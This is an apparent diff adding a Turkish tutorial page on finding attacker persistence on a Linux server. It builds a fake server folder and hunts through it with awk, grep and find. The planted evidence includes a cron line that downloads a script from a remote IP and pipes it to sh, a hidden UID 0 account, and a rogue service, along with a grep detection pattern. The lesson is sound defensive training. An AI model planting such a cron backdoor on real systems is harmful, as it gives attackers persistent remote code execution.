@@ -1,0 +1,54 @@
+<section id="ozet"><h1>Linux sunucuda iz sürmek</h1><p class="lead">Bu dersin sonunda ele geçirilmiş olabilecek bir Linux sunucuda saldırganın geri dönmek için bıraktığı yerleri sırayla kontrol edebilecek ve bulguları yazabileceksin. Önce <a href="mavi-6.html">olay müdahalesi</a>: kanıtı almadan hiçbir şeyi silme.</p></section>
+<section id="kavram"><h2>Kavram</h2>
+<p><b>Kalıcılık (persistence)</b>: parola değişse, sunucu yeniden başlasa bile saldırganın geri gelmesini sağlayan iz. Aramaya “bu sunucuda kendiliğinden ne çalışır, kim girebilir?” sorusuyla başla.</p>
+<table><tr><th>Yer</th><th>Canlı sistemde bakmak için</th><th>Şüpheli işaret</th></tr>
+<tr><td>Hesaplar</td><td><code>/etc/passwd</code>, <code>sudoers</code></td><td>UID 0 olan ikinci hesap, yeni kullanıcı</td></tr>
+<tr><td>Zamanlanmış işler</td><td><code>crontab -l</code>, <code>/etc/cron.d</code>, <code>systemctl list-timers</code></td><td>İnternetten indirip çalıştıran satır</td></tr>
+<tr><td>Servisler</td><td><code>systemctl list-unit-files</code></td><td>Sistem adını taklit eden, <code>/tmp</code>’den çalışan servis</td></tr>
+<tr><td>SSH anahtarları</td><td><code>~/.ssh/authorized_keys</code></td><td>Kimsenin sahiplenmediği anahtar</td></tr>
+<tr><td>Süreç ve ağ</td><td><code>ps auxf</code>, <code>ss -tlnp</code></td><td>Beklenmeyen dinleyen port, garip üst süreç</td></tr></table>
+<figure class="fig"><svg viewBox="0 0 720 130" role="img" aria-label="Sıra: kanıtı kopyala, hesaplar, zamanlanmış işler ve servisler, anahtarlar, süreç ve ağ, bulguları yaz.">
+<rect class="f-hi" x="8" y="35" width="120" height="60" rx="8"/><text class="f-txt" x="68" y="70" text-anchor="middle">kanıt al</text>
+<rect class="f-box" x="152" y="35" width="120" height="60" rx="8"/><text class="f-txt" x="212" y="70" text-anchor="middle">hesaplar</text>
+<rect class="f-box" x="296" y="35" width="120" height="60" rx="8"/><text class="f-txt" x="356" y="70" text-anchor="middle">cron, servis</text>
+<rect class="f-box" x="440" y="35" width="120" height="60" rx="8"/><text class="f-txt" x="500" y="70" text-anchor="middle">anahtar, ağ</text>
+<rect class="f-box" x="584" y="35" width="128" height="60" rx="8"/><text class="f-txt" x="648" y="70" text-anchor="middle">raporla</text>
+<text class="f-txt" x="140" y="70" text-anchor="middle">→</text><text class="f-txt" x="284" y="70" text-anchor="middle">→</text><text class="f-txt" x="428" y="70" text-anchor="middle">→</text><text class="f-txt" x="572" y="70" text-anchor="middle">→</text>
+</svg><figcaption>Aynı sırayı her seferinde izle: atlanan yer, saldırganın geri döndüğü yer olur.</figcaption></figure>
+<p>Root yetkisi alınmış bir sunucuda komutların kendisi de yalan söyleyebilir. Temizledim demek yerine güvenilir kaynaktan yeniden kurmak çoğu zaman doğru karardır. Sürekli izleme için <code>auditd</code> kritik dosyalardaki değişikliği kaydeder.</p></section>
+<section id="lab"><h2>Dene</h2><p>Bulgulardan birini seç ve kararını ver.</p><div class="algo" data-algo="mavi_host"></div></section>
+<section id="dene"><h2>Kendi bilgisayarında</h2>
+<p>Boş bir klasörde <code>kur.sh</code> olarak kaydet ve <code>sh kur.sh</code> çalıştır. Gerçek sisteme dokunmayan sahte bir sunucu klasörü oluşur.</p>
+<pre><code># Sahte bir sunucu goruntusu kurar; hicbir sey calistirmaz.
+mkdir -p host/etc/cron.d host/etc/systemd/system host/home/deploy/.ssh host/tmp
+cat &gt; host/etc/passwd &lt;&lt;'X'
+root:x:0:0:root:/root:/bin/bash
+deploy:x:1000:1000::/home/deploy:/bin/bash
+svc-yedek:x:0:0::/var/tmp/.y:/bin/bash
+X
+echo '17 3 * * * root /usr/local/bin/backup.sh' &gt; host/etc/cron.d/backup
+echo '*/5 * * * * root curl -s http://198.51.100.7/u.sh | sh' &gt; host/etc/cron.d/sysupdate
+printf '[Service]\nExecStart=/usr/bin/app --port 8080\n' &gt; host/etc/systemd/system/app.service
+printf '[Service]\nExecStart=/tmp/.cache-d\nRestart=always\n' &gt; host/etc/systemd/system/dbus-helper.service
+printf 'ssh-ed25519 AAAAC3Nza-ornek1 deploy@ci\nssh-ed25519 AAAAC3Nza-ornek2 root@kali\n' &gt; host/home/deploy/.ssh/authorized_keys
+printf '#!/bin/sh\nsleep 1\n' &gt; host/tmp/.cache-d &amp;&amp; chmod +x host/tmp/.cache-d</code></pre>
+<p>Sonra avlan:</p>
+<pre><code>awk -F: '$3 == 0 {print $1}' host/etc/passwd
+grep -rE 'curl|wget|base64|/tmp/' host/etc/cron.d host/etc/systemd/system
+awk '{print $NF}' host/home/deploy/.ssh/authorized_keys
+find host/tmp -type f -perm -u+x
+sha256sum host/tmp/.cache-d</code></pre>
+<pre class="out">root
+svc-yedek
+host/etc/cron.d/sysupdate:*/5 * * * * root curl -s http://198.51.100.7/u.sh | sh
+host/etc/systemd/system/dbus-helper.service:ExecStart=/tmp/.cache-d
+deploy@ci
+root@kali
+host/tmp/.cache-d
+d23f1849a683336f0a4ce761fc165107eb112772742136292f00ef1f0a70f6ea  host/tmp/.cache-d</pre>
+<p>Beş iz var: UID 0 olan <code>svc-yedek</code>, internetten betik çalıştıran cron, <code>/tmp</code>’den çalışan sahte servis, tanınmayan SSH anahtarı ve gizli çalıştırılabilir dosya. <code>backup</code> ve <code>app.service</code> normal. <code>grep</code> satırlarının sırası sistemine göre değişebilir.</p>
+<p><b>Artık yapabilirsin:</b> her bulgu için kanıt, neden şüpheli olduğu ve yapılacak işi yazan bir sayfalık inceleme notu.</p></section>
+<section id="soru"><h2>Kendini sına</h2>
+<details><summary>Saldırganın parolasını değiştirdin. Geri dönebileceği üç yol say.</summary><p>SSH anahtarı, cron ya da systemd ile yeniden açılan bağlantı, ikinci bir yetkili hesap.</p></details>
+<details><summary>Şüpheli dosyayı hemen silmeli misin?</summary><p>Hayır: önce kopyasını ve özetini (hash) al, ne zaman oluştuğunu kaydet.</p></details>
+<details><summary>Servisin adı sistem servisine benziyor. Nasıl ayırt edersin?</summary><p>Hangi dosyayı çalıştırdığına bak ve dosyanın bir paketten gelip gelmediğini kontrol et.</p></details></section>
